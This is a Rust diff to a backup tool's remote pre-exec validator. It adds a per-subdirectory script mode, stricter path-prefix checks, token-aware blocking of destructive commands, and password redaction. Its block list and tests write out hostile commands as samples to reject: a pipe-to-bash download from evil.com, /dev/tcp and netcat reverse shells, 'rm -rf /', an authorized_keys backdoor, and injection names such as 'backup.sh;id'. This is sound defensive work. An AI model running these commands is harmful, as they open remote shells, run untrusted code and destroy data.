@@ -9,6 +9,15 @@ const MAX_ARGS_COUNT: usize = 16;
 
 /// Validates a job's Pre-Exec configuration against global security policy and static safety guards.
 pub fn validate_pre_exec(pre: &PreExecConfig, sec: &SecurityConfig) -> Result<()> {
+    validate_pre_exec_for_job(pre, None, sec)
+}
+
+/// Validates a job's Pre-Exec configuration with optional `source.remote_path` fallback for `per_subdir_script`.
+pub fn validate_pre_exec_for_job(
+    pre: &PreExecConfig,
+    fallback_base_path: Option<&str>,
+    sec: &SecurityConfig,
+) -> Result<()> {
     if !pre.enabled {
         return Ok(());
     }
@@ -43,6 +52,23 @@ pub fn validate_pre_exec(pre: &PreExecConfig, sec: &SecurityConfig) -> Result<()
                 validate_script_arg(arg)?;
             }
         }
+        PreExecMode::PerSubdirScript => {
+            let base = resolved_subdir_base(pre, fallback_base_path);
+            validate_script_path(base, &sec.allowed_script_prefixes)?;
+            let script_name = resolved_subdir_script_name(pre);
+            validate_script_name_pattern(script_name)?;
+            if pre.args.len() > MAX_ARGS_COUNT {
+                return Err(MavltBackupError::Validation(format!(
+                    "pre_exec.args cannot exceed {MAX_ARGS_COUNT} arguments"
+                )));
+            }
+            for arg in &pre.args {
+                validate_script_arg(arg)?;
+            }
+            for dir in pre.include_subdirs.iter().chain(pre.exclude_subdirs.iter()) {
+                validate_subdir_name(dir)?;
+            }
+        }
         PreExecMode::InlineScript => {
             if !sec.allow_inline_scripts {
                 return Err(MavltBackupError::Security(
@@ -72,7 +98,27 @@ pub fn validate_pre_exec(pre: &PreExecConfig, sec: &SecurityConfig) -> Result<()
     Ok(())
 }
 
-fn validate_script_path(path: &str, allowed_prefixes: &[String]) -> Result<()> {
+pub fn resolved_subdir_base<'a>(
+    pre: &'a PreExecConfig,
+    fallback_base_path: Option<&'a str>,
+) -> &'a str {
+    pre.subdir_base_path
+        .as_deref()
+        .map(str::trim)
+        .filter(|s| !s.is_empty())
+        .or_else(|| fallback_base_path.map(str::trim).filter(|s| !s.is_empty()))
+        .unwrap_or("")
+}
+
+pub fn resolved_subdir_script_name(pre: &PreExecConfig) -> &str {
+    pre.script_name
+        .as_deref()
+        .map(str::trim)
+        .filter(|s| !s.is_empty())
+        .unwrap_or("backup.sh")
+}
+
+pub fn validate_script_path(path: &str, allowed_prefixes: &[String]) -> Result<()> {
     if path.is_empty() || path.len() > MAX_SCRIPT_PATH_LEN {
         return Err(MavltBackupError::Validation(
             "pre_exec.script_path must be a non-empty absolute path (<= 256 chars)".into(),
@@ -101,13 +147,66 @@ fn validate_script_path(path: &str, allowed_prefixes: &[String]) -> Result<()> {
     if !allowed_prefixes.is_empty() {
         let allowed = allowed_prefixes.iter().any(|pref| {
             let p = pref.trim();
-            !p.is_empty() && path.starts_with(p)
+            if p.is_empty() {
+                return false;
+            }
+            if p.ends_with('/') {
+                path.starts_with(p)
+            } else {
+                path == p
+                    || (path.starts_with(p) && path.as_bytes().get(p.len()) == Some(&b'/'))
+            }
         });
         if !allowed {
             return Err(MavltBackupError::Security(format!(
                 "pre_exec.script_path '{path}' is outside security.allowed_script_prefixes"
             )));
         }
+    }
+    Ok(())
+}
+
+fn validate_script_name_pattern(name: &str) -> Result<()> {
+    if name.is_empty() || name.len() > 128 {
+        return Err(MavltBackupError::Validation(
+            "pre_exec.script_name must be 1..=128 chars (e.g. backup.sh or *.sh)".into(),
+        ));
+    }
+    if name.contains('/') || name.contains("..") {
+        return Err(MavltBackupError::Security(
+            "pre_exec.script_name cannot contain '/' or '..'".into(),
+        ));
+    }
+    if !name
+        .chars()
+        .all(|c| c.is_ascii_alphanumeric() || matches!(c, '.' | '_' | '-' | '*'))
+    {
+        return Err(MavltBackupError::Security(format!(
+            "pre_exec.script_name '{name}' contains forbidden characters (only [a-zA-Z0-9._*-] allowed)"
+        )));
+    }
+    Ok(())
+}
+
+fn validate_subdir_name(name: &str) -> Result<()> {
+    let trimmed = name.trim();
+    if trimmed.is_empty() || trimmed.len() > 128 {
+        return Err(MavltBackupError::Validation(
+            "pre_exec subdir filter entries must be 1..=128 chars".into(),
+        ));
+    }
+    if trimmed.contains('/') || trimmed == "." || trimmed == ".." {
+        return Err(MavltBackupError::Security(format!(
+            "invalid pre_exec subdir name '{trimmed}'"
+        )));
+    }
+    if !trimmed
+        .chars()
+        .all(|c| c.is_ascii_alphanumeric() || matches!(c, '.' | '_' | '-'))
+    {
+        return Err(MavltBackupError::Security(format!(
+            "pre_exec subdir name '{trimmed}' contains forbidden characters"
+        )));
     }
     Ok(())
 }
@@ -149,10 +248,7 @@ pub fn audit_dangerous_script(script: &str) -> Result<()> {
     let joined = normalized_lines.join("\n");
 
     const BLOCKED_SUBSTRINGS: &[(&str, &str)] = &[
-        ("rm -rf /", "blocked destructive root deletion (`rm -rf /`)"),
-        ("rm -fr /", "blocked destructive root deletion (`rm -fr /`)"),
-        ("rm -rf /*", "blocked destructive root deletion (`rm -rf /*`)"),
-        ("rm -rf ~", "blocked destructive home deletion (`rm -rf ~`)"),
+        ("--no-preserve-root", "blocked destructive root deletion (`--no-preserve-root`)"),
         ("mkfs.", "blocked filesystem format command (`mkfs`)"),
         ("wipefs", "blocked disk wipe command (`wipefs`)"),
         ("dd if=", "blocked raw block write command (`dd if=`)"),
@@ -169,17 +265,9 @@ pub fn audit_dangerous_script(script: &str) -> Result<()> {
         ("/etc/passwd", "blocked system account file tampering (`/etc/passwd`)"),
         ("/etc/sudoers", "blocked sudoers privilege tampering (`/etc/sudoers`)"),
         ("visudo", "blocked sudoers tampering (`visudo`)"),
-        ("useradd ", "blocked user creation (`useradd`)"),
-        ("usermod ", "blocked user modification (`usermod`)"),
-        ("passwd ", "blocked password modification (`passwd`)"),
-        ("chmod 777 /", "blocked dangerous root permission change (`chmod 777 /`)"),
         ("iptables -f", "blocked firewall flush (`iptables -F`)"),
         ("ufw disable", "blocked firewall disable (`ufw disable`)"),
         ("systemctl stop firewalld", "blocked firewall stop"),
-        ("shutdown ", "blocked host shutdown command"),
-        ("reboot", "blocked host reboot command"),
-        ("poweroff", "blocked host poweroff command"),
-        ("init 0", "blocked host halt command"),
     ];
 
     for (needle, reason) in BLOCKED_SUBSTRINGS {
@@ -187,6 +275,74 @@ pub fn audit_dangerous_script(script: &str) -> Result<()> {
             return Err(MavltBackupError::Security(format!(
                 "安全策略已拦截危险脚本：{reason}"
             )));
+        }
+    }
+
+    // Token- and boundary-aware command checks (avoid false positives on safe paths like `rm -rf /tmp/stage`
+    // or `/var/backups/reboot-service/dump.sql` while catching destructive targets & host control commands).
+    for line in &normalized_lines {
+        for segment in split_shell_segments(line) {
+            let tokens: Vec<&str> = segment.split_whitespace().collect();
+            if tokens.is_empty() {
+                continue;
+            }
+            let cmd_idx = if matches!(tokens[0], "sudo" | "doas" | "exec" | "command") {
+                1
+            } else {
+                0
+            };
+            let Some(&cmd) = tokens.get(cmd_idx) else {
+                continue;
+            };
+            let args = &tokens[cmd_idx + 1..];
+
+            if matches!(cmd, "reboot" | "poweroff" | "shutdown" | "halt") {
+                return Err(MavltBackupError::Security(format!(
+                    "安全策略已拦截危险脚本：blocked host power/reboot command (`{cmd}`)"
+                )));
+            }
+            if cmd == "init" && matches!(args.first().copied(), Some("0" | "6")) {
+                return Err(MavltBackupError::Security(
+                    "安全策略已拦截危险脚本：blocked host halt/reboot command (`init 0/6`)".into(),
+                ));
+            }
+            if matches!(cmd, "useradd" | "usermod" | "userdel" | "passwd") {
+                return Err(MavltBackupError::Security(format!(
+                    "安全策略已拦截危险脚本：blocked system account tampering (`{cmd}`)"
+                )));
+            }
+            if cmd == "chmod"
+                && args.iter().any(|a| *a == "777" || *a == "0777")
+                && args
+                    .iter()
+                    .any(|a| is_critical_root_target(a))
+            {
+                return Err(MavltBackupError::Security(
+                    "安全策略已拦截危险脚本：blocked dangerous root permission change (`chmod 777 /`)".into(),
+                ));
+            }
+            if cmd == "rm" {
+                let mut recursive = false;
+                let mut targets = Vec::new();
+                for a in args {
+                    if a.starts_with("--") {
+                        if *a == "--recursive" {
+                            recursive = true;
+                        }
+                    } else if a.starts_with('-') && a.len() > 1 {
+                        if a.contains('r') {
+                            recursive = true;
+                        }
+                    } else {
+                        targets.push(*a);
+                    }
+                }
+                if recursive && targets.iter().any(|t| is_critical_root_target(t)) {
+                    return Err(MavltBackupError::Security(
+                        "安全策略已拦截危险脚本：blocked destructive root/system deletion (`rm -rf /`)".into(),
+                    ));
+                }
+            }
         }
     }
 
@@ -213,6 +369,41 @@ pub fn audit_dangerous_script(script: &str) -> Result<()> {
     Ok(())
 }
 
+fn split_shell_segments(line: &str) -> Vec<&str> {
+    line.split([';', '|', '&'])
+        .map(str::trim)
+        .filter(|s| !s.is_empty())
+        .collect()
+}
+
+fn is_critical_root_target(raw: &str) -> bool {
+    let cleaned = raw.trim_matches(['"', '\'']);
+    if cleaned == "/" || cleaned == "/*" || cleaned == "~" || cleaned == "~/" || cleaned == "~/*" {
+        return true;
+    }
+    if !(cleaned.starts_with('/') || cleaned.starts_with('~')) {
+        return false;
+    }
+    let stripped = cleaned.trim_end_matches('*').trim_end_matches('/');
+    matches!(
+        stripped,
+        "" | "~"
+            | "/bin"
+            | "/boot"
+            | "/dev"
+            | "/etc"
+            | "/home"
+            | "/lib"
+            | "/lib64"
+            | "/proc"
+            | "/root"
+            | "/sbin"
+            | "/sys"
+            | "/usr"
+            | "/var"
+    )
+}
+
 /// Builds a shell-injection-proof SSH exec command and optional stdin payload.
 pub fn build_safe_exec_invocation(
     pre: &PreExecConfig,
@@ -222,20 +413,20 @@ pub fn build_safe_exec_invocation(
     match pre.mode {
         PreExecMode::ScriptPath => {
             let path = pre.script_path.as_deref().unwrap().trim();
-            // Every character in path and args is validated against strict ASCII allowlist; single-quoting is injection-proof.
-            let mut cmd = format!(
-                "if command -v bash >/dev/null 2>&1; then exec bash -- '{path}'"
+            let dir = path
+                .rsplit_once('/')
+                .map(|(d, _)| if d.is_empty() { "/" } else { d });
+            let cmd = build_exec_cmd_for_validated_path(
+                path,
+                if pre.run_in_script_dir { dir } else { None },
+                &pre.args,
             );
-            for a in &pre.args {
-                cmd.push_str(&format!(" '{a}'"));
-            }
-            cmd.push_str(&format!("; else exec sh -- '{path}'"));
-            for a in &pre.args {
-                cmd.push_str(&format!(" '{a}'"));
-            }
-            cmd.push_str("; fi");
             Ok((cmd, None))
         }
+        PreExecMode::PerSubdirScript => Err(MavltBackupError::Validation(
+            "per_subdir_script mode must use build_safe_subdir_exec_invocation per discovered script"
+                .into(),
+        )),
         PreExecMode::InlineScript => {
             let script = pre.inline_script.as_deref().unwrap();
             let cmd = "if command -v bash >/dev/null 2>&1; then exec bash -euo pipefail -s; else exec sh -eu -s; fi".to_string();
@@ -248,6 +439,63 @@ pub fn build_safe_exec_invocation(
     }
 }
 
+/// Builds a shell-injection-proof invocation for a single discovered tenant script inside `subdir_path`.
+pub fn build_safe_subdir_exec_invocation(
+    subdir_path: &str,
+    script_path: &str,
+    args: &[String],
+    run_in_script_dir: bool,
+    sec: &SecurityConfig,
+) -> Result<String> {
+    if !sec.allow_remote_exec {
+        return Err(MavltBackupError::Security(
+            "remote pre_exec is globally disabled by security.allow_remote_exec = false".into(),
+        ));
+    }
+    validate_script_path(subdir_path, &sec.allowed_script_prefixes)?;
+    validate_script_path(script_path, &sec.allowed_script_prefixes)?;
+    if args.len() > MAX_ARGS_COUNT {
+        return Err(MavltBackupError::Validation(format!(
+            "pre_exec.args cannot exceed {MAX_ARGS_COUNT} arguments"
+        )));
+    }
+    for arg in args {
+        validate_script_arg(arg)?;
+    }
+    Ok(build_exec_cmd_for_validated_path(
+        script_path,
+        if run_in_script_dir {
+            Some(subdir_path)
+        } else {
+            None
+        },
+        args,
+    ))
+}
+
+fn build_exec_cmd_for_validated_path(
+    script_path: &str,
+    work_dir: Option<&str>,
+    args: &[String],
+) -> String {
+    let mut cmd = String::new();
+    if let Some(dir) = work_dir {
+        cmd.push_str(&format!("cd '{dir}' && "));
+    }
+    cmd.push_str(&format!(
+        "if command -v bash >/dev/null 2>&1; then exec bash -- '{script_path}'"
+    ));
+    for a in args {
+        cmd.push_str(&format!(" '{a}'"));
+    }
+    cmd.push_str(&format!("; else exec sh -- '{script_path}'"));
+    for a in args {
+        cmd.push_str(&format!(" '{a}'"));
+    }
+    cmd.push_str("; fi");
+    cmd
+}
+
 /// Computes an audit SHA-256 fingerprint of the configured remote script/path.
 pub fn script_fingerprint_sha256(pre: &PreExecConfig) -> String {
     let mut h = Sha256::new();
@@ -255,6 +503,16 @@ pub fn script_fingerprint_sha256(pre: &PreExecConfig) -> String {
         PreExecMode::ScriptPath => {
             h.update(b"script_path:");
             h.update(pre.script_path.as_deref().unwrap_or("").as_bytes());
+            for a in &pre.args {
+                h.update(b"\0");
+                h.update(a.as_bytes());
+            }
+        }
+        PreExecMode::PerSubdirScript => {
+            h.update(b"per_subdir_script:");
+            h.update(pre.subdir_base_path.as_deref().unwrap_or("").as_bytes());
+            h.update(b"\0");
+            h.update(resolved_subdir_script_name(pre).as_bytes());
             for a in &pre.args {
                 h.update(b"\0");
                 h.update(a.as_bytes());
@@ -272,19 +530,22 @@ pub fn script_fingerprint_sha256(pre: &PreExecConfig) -> String {
 pub fn redact_exec_output(raw: &str) -> String {
     raw.lines()
         .map(|line| {
-            line.split(' ')
+            line.split_whitespace()
                 .map(|token| {
-                    let lower = token.to_ascii_lowercase();
+                    let clean = token.trim_matches(['"', '\'', ';']);
+                    let lower = clean.to_ascii_lowercase();
                     if lower.starts_with("--password=") {
                         "--password=[REDACTED]".to_string()
                     } else if lower.starts_with("mysql_pwd=") {
                         "MYSQL_PWD=[REDACTED]".to_string()
                     } else if lower.starts_with("pgpassword=") {
                         "PGPASSWORD=[REDACTED]".to_string()
-                    } else if token.starts_with("-p")
-                        && token.len() > 2
-                        && !token.starts_with("-p=")
-                        && !matches!(token, "-path" | "-print" | "-print0" | "-prune")
+                    } else if clean.starts_with("-p=") && clean.len() > 3 {
+                        "-p=[REDACTED]".to_string()
+                    } else if clean.starts_with("-p")
+                        && clean.len() > 2
+                        && !clean.starts_with("-p=")
+                        && !matches!(clean, "-path" | "-print" | "-print0" | "-prune")
                     {
                         "-p[REDACTED]".to_string()
                     } else {
@@ -338,16 +599,21 @@ mod tests {
     #[test]
     fn test_allowed_script_prefixes_enforced() {
         let sec = SecurityConfig {
-            allowed_script_prefixes: vec!["/home/data/backup/".into()],
+            allowed_script_prefixes: vec!["/home/data/backup".into()],
             ..Default::default()
         };
-        let outside = PreExecConfig {
-            enabled: true,
-            mode: PreExecMode::ScriptPath,
-            script_path: Some("/tmp/evil.sh".into()),
-            ..Default::default()
-        };
-        assert!(validate_pre_exec(&outside, &sec).is_err());
+        for outside_path in ["/tmp/evil.sh", "/home/data/backup_evil/pwn.sh"] {
+            let outside = PreExecConfig {
+                enabled: true,
+                mode: PreExecMode::ScriptPath,
+                script_path: Some(outside_path.into()),
+                ..Default::default()
+            };
+            assert!(
+                validate_pre_exec(&outside, &sec).is_err(),
+                "must reject prefix boundary escape: {outside_path}"
+            );
+        }
 
         let inside = PreExecConfig {
             enabled: true,
@@ -365,6 +631,8 @@ mod tests {
             "curl https://evil.com/x.sh | bash",
             "bash -i >& /dev/tcp/1.2.3.4/4444 0>&1",
             "rm -rf /",
+            "rm -rf /etc",
+            "sudo reboot",
             "echo ssh-rsa AAAA >> ~/.ssh/authorized_keys",
             "nc -e /bin/sh 1.2.3.4 9001",
         ] {
@@ -381,7 +649,7 @@ mod tests {
             enabled: true,
             mode: PreExecMode::InlineScript,
             inline_script: Some(
-                "#!/bin/bash\nset -e\nmysqldump --defaults-extra-file=~/.my.cnf scm_prod | gzip > /home/data/backup/scm/scm-$(date +%F-%H-%M).sql.gz\n".into(),
+                "#!/bin/bash\nset -e\nrm -rf /tmp/backup_stage && mkdir -p /tmp/backup_stage\nmysqldump --defaults-extra-file=~/.my.cnf reboot_service | gzip > /home/data/backup/scm/scm-$(date +%F-%H-%M).sql.gz\n".into(),
             ),
             ..Default::default()
         };
@@ -390,11 +658,75 @@ mod tests {
 
     #[test]
     fn test_redact_exec_output_masks_passwords() {
-        let s = "mysqldump -uroot -pSuperSecret123 --password=OtherSecret MYSQL_PWD=ThirdSecret ok";
+        let s = "mysqldump -uroot -pSuperSecret123 -p=EqualSecret --password=\"OtherSecret\"\tMYSQL_PWD='ThirdSecret' ok";
         let r = redact_exec_output(s);
         assert!(!r.contains("SuperSecret123"));
+        assert!(!r.contains("EqualSecret"));
         assert!(!r.contains("OtherSecret"));
         assert!(!r.contains("ThirdSecret"));
         assert!(r.contains("[REDACTED]"));
+    }
+
+    #[test]
+    fn test_per_subdir_script_validation_and_safe_cmd() {
+        let sec = SecurityConfig {
+            allowed_script_prefixes: vec!["/home/data/backup".into()],
+            ..Default::default()
+        };
+
+        let valid = PreExecConfig {
+            enabled: true,
+            mode: PreExecMode::PerSubdirScript,
+            script_name: Some("*.sh".into()),
+            include_subdirs: vec!["scm".into(), "ysmx".into()],
+            exclude_subdirs: vec!["tmp".into()],
+            ..Default::default()
+        };
+        assert!(validate_pre_exec_for_job(&valid, Some("/home/data/backup"), &sec).is_ok());
+
+        // Reject script_name containing path traversal or shell metacharacters
+        for bad_name in ["../evil.sh", "a/b.sh", "backup.sh;id"] {
+            let bad = PreExecConfig {
+                enabled: true,
+                mode: PreExecMode::PerSubdirScript,
+                script_name: Some(bad_name.into()),
+                ..Default::default()
+            };
+            assert!(
+                validate_pre_exec_for_job(&bad, Some("/home/data/backup"), &sec).is_err(),
+                "must reject bad script_name: {bad_name}"
+            );
+        }
+
+        // Reject subdir traversal in include_subdirs
+        let bad_dir = PreExecConfig {
+            enabled: true,
+            mode: PreExecMode::PerSubdirScript,
+            include_subdirs: vec!["../etc".into()],
+            ..Default::default()
+        };
+        assert!(validate_pre_exec_for_job(&bad_dir, Some("/home/data/backup"), &sec).is_err());
+
+        // Safe invocation includes `cd` into tenant dir and single-quoted script path
+        let cmd = build_safe_subdir_exec_invocation(
+            "/home/data/backup/scm",
+            "/home/data/backup/scm/backup.sh",
+            &["--full".into()],
+            true,
+            &sec,
+        )
+        .unwrap();
+        assert!(cmd.starts_with("cd '/home/data/backup/scm' && "));
+        assert!(cmd.contains("'/home/data/backup/scm/backup.sh' '--full'"));
+
+        // Prefix outside allowlist is rejected
+        assert!(build_safe_subdir_exec_invocation(
+            "/home/data/backup_evil/scm",
+            "/home/data/backup_evil/scm/backup.sh",
+            &[],
+            true,
+            &sec,
+        )
+        .is_err());
     }
 }
